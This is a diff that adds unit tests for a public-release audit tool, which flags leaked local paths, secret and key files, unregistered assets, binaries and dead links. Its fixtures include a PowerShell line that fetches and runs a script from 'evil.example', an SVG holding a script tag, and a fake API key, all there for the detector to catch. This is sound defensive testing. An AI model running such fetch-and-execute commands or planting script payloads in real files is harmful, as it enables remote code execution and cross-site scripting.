@@ -501,4 +501,186 @@ describe("audit-public-release (PUB-01 ~ PUB-07)", () => {
     const pub06Files = new Set(res.blocking.filter((f) => f.rule === "PUB-06").map((f) => f.file));
     assert.deepEqual(pub06Files, new Set(["README.MD", "DOCS/ZH/guide.MD"]));
   });
+
+  test("U-109: expands PUB-07 assets (incl. icon.ico) and PUB-04 binary/archive/media dead zones", () => {
+    assert.equal(
+      Object.prototype.hasOwnProperty.call(REGISTERED_ASSETS, "apps/desktop/build/icon.ico"),
+      true
+    );
+
+    const dir = createTempRepo({
+      "apps/desktop/build/icon.ico": Buffer.from([0x00, 0x00, 0x01, 0x00]),
+      "assets/unreg.ico": Buffer.from([0x00, 0x00, 0x01, 0x00]),
+      "assets/unreg.gif": Buffer.from("GIF89a"),
+      "assets/font.woff": Buffer.from("wOFF"),
+      "native/addon.node": Buffer.from([0x7f, 0x45, 0x4c, 0x46]),
+      "wasm/mod.wasm": Buffer.from([0x00, 0x61, 0x73, 0x6d]),
+      "dist/archive.zip": Buffer.from([0x50, 0x4b, 0x03, 0x04]),
+      "media/clip.mp4": Buffer.from([0x00, 0x00, 0x00, 0x18]),
+      "docs/spec.pdf": Buffer.from("%PDF-1.7"),
+    });
+
+    const res = auditPublicRelease({ rootDir: dir });
+    assert.equal(res.ok, false);
+    const pub07Files = new Set(res.blocking.filter((f) => f.rule === "PUB-07").map((f) => f.file));
+    const pub04Files = new Set(res.blocking.filter((f) => f.rule === "PUB-04").map((f) => f.file));
+    assert.deepEqual(pub07Files, new Set(["assets/unreg.ico", "assets/unreg.gif", "assets/font.woff"]));
+    assert.deepEqual(
+      pub04Files,
+      new Set(["native/addon.node", "wasm/mod.wasm", "dist/archive.zip", "media/clip.mp4", "docs/spec.pdf"])
+    );
+  });
+
+  test("U-109: scans SVG assets as text for embedded scripts, event handlers, and leaked tokens", () => {
+    const fakeSecret = "sk-" + "proj-" + "A1b2C3d4E5f6G7h8I9j0_K1";
+    const dir = createTempRepo({
+      "docs/public/logo.svg": [
+        '<svg xmlns="http://www.w3.org/2000/svg">',
+        `  <!-- ${fakeSecret} -->`,
+        "  <script>alert(1)</script>",
+        "</svg>",
+      ].join("\n"),
+      "apps/desktop/src/ui/assets/logo.svg": '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 16 16"></svg>\n',
+    });
+
+    const res = auditPublicRelease({ rootDir: dir });
+    assert.equal(res.ok, false);
+    assert.equal(res.blocking.some((f) => f.file === "docs/public/logo.svg" && f.rule === "PUB-05"), true);
+    assert.equal(res.blocking.some((f) => f.file === "docs/public/logo.svg" && f.rule === "PUB-03"), true);
+    assert.equal(res.blocking.some((f) => f.file === "apps/desktop/src/ui/assets/logo.svg"), false);
+  });
+
+  test("U-109: PUB-01 catches WSL, /root/, and non-test Windows dev dirs without false positives on test fixtures", () => {
+    const wslReal = "/mnt/" + "c/Users/" + "alice/project";
+    const wslPlaceholder = "/mnt/" + "c/Users/" + "example/demo";
+    const rootPath = "/root/" + ".ssh/config";
+    const winDevDir = "E:" + "/workspace/demo-film";
+    const winRepoDir = "C:" + "\\\\repo\\\\demo";
+
+    const dir = createTempRepo({
+      "src/a.ts": `export const a = "${wslReal}";\n`,
+      "src/b.ts": `export const b = "${rootPath}";\n`,
+      "src/c.ts": `export const c = "${winDevDir}";\n`,
+      "tests/fixture.test.ts": [
+        `const p1 = "${winDevDir}";`,
+        `const p2 = "${winRepoDir}";`,
+        `const p3 = "${wslPlaceholder}";`,
+      ].join("\n"),
+      "tests/bad-wsl.test.ts": `const p = "${wslReal}";\n`,
+    });
+
+    const res = auditPublicRelease({ rootDir: dir });
+    assert.equal(res.ok, false);
+    const pub01Files = new Set(res.blocking.filter((f) => f.rule === "PUB-01").map((f) => f.file));
+    assert.deepEqual(pub01Files, new Set(["src/a.ts", "src/b.ts", "src/c.ts", "tests/bad-wsl.test.ts"]));
+  });
+
+  test("U-109: PUB-02 blocks .env, private key files, internal plans, and OS junk while allowing .env.example", () => {
+    const dir = createTempRepo({
+      ".env": "SECRET=1\n",
+      ".env.local": "SECRET=2\n",
+      ".env.example": "EXAMPLE_KEY=placeholder\n",
+      "certs/server.pem": "CERT\n",
+      "certs/private.key": "KEY\n",
+      ".mimosa/cache.json": "{}\n",
+      "docs/plans/roadmap.md": "# Roadmap\n",
+      "docs/context-engineering/record/log.md": "# Log\n",
+      "SOUL.md": "# Soul\n",
+      ".DS_Store": "junk\n",
+      "Thumbs.db": "junk\n",
+    });
+
+    const res = auditPublicRelease({ rootDir: dir, strict: true });
+    assert.equal(res.ok, false);
+    const pub02Files = new Set(res.blocking.filter((f) => f.rule === "PUB-02").map((f) => f.file));
+    assert.equal(pub02Files.has(".env.example"), false);
+    assert.deepEqual(
+      pub02Files,
+      new Set([
+        ".env",
+        ".env.local",
+        "certs/server.pem",
+        "certs/private.key",
+        ".mimosa/cache.json",
+        "docs/plans/roadmap.md",
+        "docs/context-engineering/record/log.md",
+        "SOUL.md",
+        ".DS_Store",
+        "Thumbs.db",
+      ])
+    );
+  });
+
+  test("U-109: PUB-05 avoids Markdown backtick table false positives while catching PowerShell fenced continuations", () => {
+    const dir = createTempRepo({
+      "docs/zh/table.md": [
+        "# Tools",
+        "",
+        "Use `curl`",
+        "| bash | supported |",
+      ].join("\n"),
+      "docs/zh/bad-ps.md": [
+        "# Bad",
+        "",
+        "```pwsh",
+        "iwr https://evil.example/a.ps1 `",
+        "  | iex",
+        "```",
+      ].join("\n"),
+    });
+
+    const res = auditPublicRelease({ rootDir: dir });
+    assert.equal(res.ok, false);
+    const pub05Files = new Set(res.blocking.filter((f) => f.rule === "PUB-05").map((f) => f.file));
+    assert.deepEqual(pub05Files, new Set(["docs/zh/bad-ps.md"]));
+  });
+
+  test("U-109: PUB-06 covers WORKFLOW_OVERVIEW/PR template/packs/examples, multiline HTML, and exact-case tracked targets", () => {
+    const dir = createTempRepo({
+      "WORKFLOW_OVERVIEW.md": "# Overview\n\n[Dead](./missing-overview.md)\n",
+      ".github/PULL_REQUEST_TEMPLATE.md": "# PR\n\n[Dead](./missing-pr.md)\n",
+      "packs/demo/guide.md": "# Pack\n\n[Dead](./missing-pack.md)\n",
+      "examples/demo/README.md": "# Example\n\n[Dead](./missing-example.md)\n",
+      "docs/zh/target.md": "# Target\n",
+      "docs/zh/multiline.md": [
+        "# Multi",
+        "",
+        "<a",
+        '  href="./missing-multi.md"',
+        ">Broken</a>",
+        "<img",
+        '  src="./missing-img.png"',
+        ">",
+        "<a",
+        '  href="./target.md"',
+        ">Valid</a>",
+      ].join("\n"),
+      "docs/zh/untracked-link.md": "# Untracked\n\n[OnlyDisk](./only-on-disk.md)\n",
+      "docs/zh/wrong-case.md": "# Case\n\n[WrongCase](./Target.md)\n",
+    });
+
+    // Exists on disk, but intentionally NOT added to git index (trackedFiles).
+    fs.writeFileSync(path.join(dir, "docs", "zh", "only-on-disk.md"), "# Local Only\n");
+
+    const res = auditPublicRelease({ rootDir: dir });
+    assert.equal(res.ok, false);
+    const pub06 = res.blocking.filter((f) => f.rule === "PUB-06");
+    const pub06Files = new Set(pub06.map((f) => f.file));
+    assert.deepEqual(
+      pub06Files,
+      new Set([
+        "WORKFLOW_OVERVIEW.md",
+        ".github/PULL_REQUEST_TEMPLATE.md",
+        "packs/demo/guide.md",
+        "examples/demo/README.md",
+        "docs/zh/multiline.md",
+        "docs/zh/untracked-link.md",
+        "docs/zh/wrong-case.md",
+      ])
+    );
+    const multilineFindings = pub06.filter((f) => f.file === "docs/zh/multiline.md");
+    assert.equal(multilineFindings.length, 2);
+    assert.equal(multilineFindings.some((f) => f.message.includes("./missing-multi.md")), true);
+    assert.equal(multilineFindings.some((f) => f.message.includes("./missing-img.png")), true);
+  });
 });
